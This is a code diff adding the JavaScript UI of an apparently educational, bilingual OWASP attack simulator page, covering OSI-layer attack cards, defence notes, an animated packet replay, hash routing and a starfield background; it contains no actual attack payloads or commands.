+/* ---------- OSI page ---------- */
+let osiL=7,osiA=0,runId=0;
+function renderOSI(){
+ $('stack7').innerHTML=LAYERS.map(l=>`<button type="button" data-l="${l.n}" class="${l.n===osiL?'on':''}"><span class="n">${l.n}</span><span>${loc(l,'name')}<small>${loc(l,'pdu')} \u00b7 ${l.atk.length} ${tr('attacks','هجمات')}</small></span></button>`).join('');
+ $('stack7').querySelectorAll('button').forEach(b=>b.onclick=()=>{osiL=+b.dataset.l;osiA=0;runId++;renderOSI()});
+ const L=LAYERS.find(l=>l.n===osiL),A=L.atk[osiA];
+ $('osibody').innerHTML=`<div class="card"><h2 style="margin-bottom:6px">${tr('Layer','الطبقة')} ${L.n}: ${loc(L,'name')}</h2><p style="color:var(--dim);margin:0">${loc(L,'what')} <i>${loc(L,'analogy')}</i></p>
+  <div class="facts"><div><span>${tr('Data unit','وحدة البيانات')}</span><b>${loc(L,'pdu')}</b></div><div><span>${tr('Protocols','البروتوكولات')}</span><b>${loc(L,'proto')}</b></div><div><span>${tr('Devices','الأجهزة')}</span><b>${loc(L,'dev')}</b></div></div>
+  <span class="lbl">${tr('What this layer adds to a web request (simplified)','ما تضيفه هذه الطبقة إلى طلب ويب (بشكل مبسط)')}</span>
+  <div class="encap">${L.n===1?`<span class="me">0100 1101 0110 1001 1100 0011 \u2026 ${tr('every header and the data, sent as signals','كل الترويسات والبيانات، تُرسل كإشارات')}</span>`:ENCAP.map(e=>`<span class="${e[1]===L.n?'me':''}">${tr(e[0],e[2])}</span>`).join('')}</div></div>
+  <div class="card" style="margin-top:14px"><h3>${tr('Attacks at layer','الهجمات على الطبقة')} ${L.n}</h3>
+  <div class="atklist">${L.atk.map((a,i)=>`<button type="button" data-a="${i}" class="${i===osiA?'on':''}">${loc(a,'name')}</button>`).join('')}</div>
+  <div class="net" id="net"><div class="wire"></div></div>
+  <div style="display:flex;gap:10px;flex-wrap:wrap;align-items:center"><button class="btn red" id="launch">${tr('Launch','إطلاق')} ${loc(A,'name')}</button>${A.lab?`<a class="btn" href="#${A.lab}">${tr('Try it hands-on in','جرّبه عملياً في')} ${A.lab.toUpperCase()}</a>`:''}</div>
+  <div class="slog" id="slog"><div>${tr('Press Launch to replay the attack step by step.','اضغط «إطلاق» لإعادة تشغيل الهجوم خطوة بخطوة.')}</div></div>
+  <div class="after" style="margin-top:14px"><div class="card def"><h3>${tr('Defence','الدفاع')}</h3><p style="margin:0;color:var(--dim)">${loc(A,'defend')}</p></div><div class="card soc"><h3>${tr('Outcome if it works','النتيجة إذا نجح')}</h3><p style="margin:0;color:var(--dim)">${loc(A,'result')}</p></div></div></div>`;
+ $('osibody').querySelectorAll('.atklist button').forEach(b=>b.onclick=()=>{osiA=+b.dataset.a;runId++;renderOSI()});
+ const nodes=[...A.nodes];const pos=i=>nodes.length===2?(i?78:22):12+i*(76/(nodes.length-1));
+ $('net').insertAdjacentHTML('beforeend',nodes.map((k,i)=>`<div class="node ${N[k][1]}" id="nd${i}" style="left:${pos(i)}%"><div class="ic">${iconFor(k)}</div><div class="nm">${tr(N[k][0],N[k][2])}</div></div>`).join('')+'<div class="plbl" id="plbl" hidden></div>');
+ $('launch').onclick=()=>play(A,pos);
+}
+async function play(A,pos){
+ const my=++runId,net=$('net'),log=$('slog'),lb=$('plbl');log.innerHTML='';$('launch').disabled=true;
+ const ART=LANG==='ar'&&A.ar&&A.ar.steps;
+ for(const[si,[f,t,label,bad,text0,burst]] of A.steps.entries()){const text=ART&&ART[si]?ART[si]:text0;
+  if(my!==runId)return;
+  lb.hidden=false;lb.textContent=label;
+  const n=burst||1;
+  for(let k=0;k<n;k++){const p=document.createElement('div');p.className='pkt'+(bad?' bad':'');p.style.left=pos(f)+'%';if(f===t)p.style.top='56px';net.appendChild(p);
+   requestAnimationFrame(()=>requestAnimationFrame(()=>{p.style.left=pos(t)+'%';if(f===t)p.style.transform='scale(1.6)'}));
+   setTimeout(()=>{p.remove();const nd=$('nd'+t);if(nd&&bad){nd.classList.remove('hit');void nd.offsetWidth;nd.classList.add('hit')}},RM?60:850);
+   if(n>1)await sleep(110)}
+  log.insertAdjacentHTML('beforeend',`<div class="${bad?'bad':''}">${text}</div>`);
+  await sleep(1300);
+ }
+ if(my!==runId)return;
+ log.insertAdjacentHTML('beforeend',`<div class="win">${tr('Attack successful:','نجح الهجوم:')} ${loc(A,'result')}</div>`);lb.hidden=true;$('launch').disabled=false;
+}
+
+/* ---------- router ---------- */
+function route(){
+ const h=location.hash.slice(1)||'home';const m=MISSIONS.find(x=>x.id===h);
+ document.querySelectorAll('.view').forEach(v=>v.classList.remove('on'));
+ document.querySelectorAll('nav a').forEach(a=>a.classList.toggle('on',a.dataset.nav===(m?'home':h)));
+ runId++;
+ if(m){$('v-lab').classList.add('on');renderLab(m);document.title=m.code+' '+loc(m,'name')+' \u00b7 '+tr('OWASP attack simulator','محاكي هجمات OWASP')}
+ else if(h==='osi'){cur=null;$('v-osi').classList.add('on');renderOSI();document.title=tr('OSI model \u00b7 OWASP attack simulator','نموذج OSI \u00b7 محاكي هجمات OWASP')}
+ else{cur=null;$('v-home').classList.add('on');renderGrid();document.title=tr('OWASP attack simulator','محاكي هجمات OWASP')}
+ if(h!=='missions')scrollTo(0,0);
+}
+addEventListener('hashchange',route);
+
+/* ---------- stars ---------- */
+const cv=$('stars');
+function stars(){const d=devicePixelRatio||1,w=innerWidth,h=innerHeight;cv.width=w*d;cv.height=h*d;const c=cv.getContext('2d');c.scale(d,d);
+ const g=c.createRadialGradient(w*.85,h*.1,0,w*.85,h*.1,w*.7);g.addColorStop(0,'rgba(11,61,145,.35)');g.addColorStop(1,'rgba(3,5,12,0)');c.fillStyle=g;c.fillRect(0,0,w,h);
+ let seed=7;const rnd=()=>(seed=(seed*16807)%2147483647)/2147483647;
+ for(let i=0;i<Math.round(w*h/2600);i++){const r=rnd()*1.3+.2;c.globalAlpha=.25+rnd()*.75;c.fillStyle=rnd()>.92?'#ffd9cf':'#fff';c.beginPath();c.arc(rnd()*w,rnd()*h,r,0,7);c.fill()}}
+const starObs=new ResizeObserver(stars);starObs.observe(document.body);
+
+applyLang();renderMini();
+$('langbtn').onclick=()=>{LANG=LANG==='ar'?'en':'ar';try{localStorage.setItem('cmc-lang',LANG)}catch(e){}closeB();applyLang();renderMini();route()};
+paintProg();route();
+}
+</script>
+</body>
+</html>
